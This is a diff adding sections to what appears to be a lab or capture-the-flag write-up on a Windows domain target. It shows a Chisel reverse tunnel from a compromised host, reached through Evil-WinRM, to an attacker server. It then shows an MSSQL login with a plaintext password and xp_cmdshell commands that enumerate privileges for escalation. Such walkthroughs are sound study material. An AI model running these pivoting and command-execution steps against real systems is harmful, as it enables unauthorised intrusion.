@@ -167,13 +167,83 @@ TcpTestSucceeded : True
 
 ```
 
-### Pivot the port with Chaesel
+### Pivot the port with Chisel
 
-#### 
+#### Take One Kali Terminal  as Chisel  as Server
+
+```
+chisel server -p 8088 --reverse
+2026/12/30 10:31:19 server: Reverse tunnelling enabled
+2026/12/30 10:31:19 server: Fingerprint iMNJI+kPnS4TrcBpEGxV17rw02S4TJgRaWPVKAR2hnc=
+2026/12/30 10:31:19 server: Listening on http://0.0.0.0:8088
+2026/12/30 10:34:14 server: session#1: Client version (1.12.0) differs from server version (1.12.0~rc2-0kali1)
+2026/12/30 10:34:14 server: session#1: Open (user=- addr=10.1.237.141:49801 remotes=R:0.0.0.0:1433:127.0.0.1:1433)
+2026/12/30 10:34:14 server: session#1: tun: proxy#R:1433=>1433: Listening
 
 ```
 
+#### Reverse to the server in windows terminal
+
 ```
+Evil-WinRM* PS C:\Users\alice.wonderland\desktop> .\chisel.exe client 10.200.148.210:8088 R:1433:127.0.0.1:1433 
+chisel.exe : 2026/12/29 18:34:10 client: Connecting to ws://10.200.148.210:8088
+    + CategoryInfo          : NotSpecified: (2026/12/29 18:3...00.148.210:8088:String) [], RemoteException
+    + FullyQualifiedErrorId : NativeCommandError
+2026/12/29 18:34:13 client: Connected (Latency 518.9612ms)
+```
+
+#### Access to MSSQL
+
+```
+impacket-mssqlclient HACK/alice.wonderland:'NewPass123!'@127.0.0.1 -windows-auth -port 1433 
+/usr/lib/python3/dist-packages/impacket/mssql/version.py:182: SyntaxWarning: 'return' in a 'finally' block
+  return string
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies 
+
+[*] Encryption required, switching to TLS
+[*] ENVCHANGE(DATABASE): Old Value: master, New Value: master
+[*] ENVCHANGE(LANGUAGE): Old Value: , New Value: us_english
+[*] ENVCHANGE(PACKETSIZE): Old Value: 4096, New Value: 16192
+[*] INFO(DC01\SQLEXPRESS): Line 1: Changed database context to 'master'.
+[*] INFO(DC01\SQLEXPRESS): Line 1: Changed language setting to us_english.
+[*] ACK: Result: 1 - Microsoft SQL Server 2019 RTM (15.0.2000)
+[!] Press help for extra shell commands
+SQL (HACK\alice.wonderland  dbo@master)> 
+
+```
+
+## Lateral Movement
+
+##### Use a few code we  basically attain anther terminal, and the SeImpersonatePrivilege is stand out
+
+```
+SQL (HACK\alice.wonderland  dbo@master)> xp_cmdshell whoami
+output                        
+---------------------------   
+nt service\mssql$sqlexpress   
+NULL                          
+SQL (HACK\alice.wonderland  dbo@master)> xp_cmdshell whoami /priv
+output                                                                             
+--------------------------------------------------------------------------------   
+NULL                                                                               
+PRIVILEGES INFORMATION                                                             
+----------------------                                                             
+NULL                                                                               
+Privilege Name                Description                               State      
+============================= ========================================= ========   
+SeAssignPrimaryTokenPrivilege Replace a process level token             Disabled   
+SeIncreaseQuotaPrivilege      Adjust memory quotas for a process        Disabled   
+SeMachineAccountPrivilege     Add workstations to domain                Disabled   
+SeChangeNotifyPrivilege       Bypass traverse checking                  Enabled    
+SeManageVolumePrivilege       Perform volume maintenance tasks          Enabled    
+SeImpersonatePrivilege        Impersonate a client after authentication Enabled    
+SeCreateGlobalPrivilege       Create global objects                     Enabled    
+SeIncreaseWorkingSetPrivilege Increase a process working set            Disabled   
+NULL                                                                               
+SQL (HACK\alice.wonderland  dbo@master)> 
+
+```
+
 ## Privilege Escalation 
 
 ## Flags  
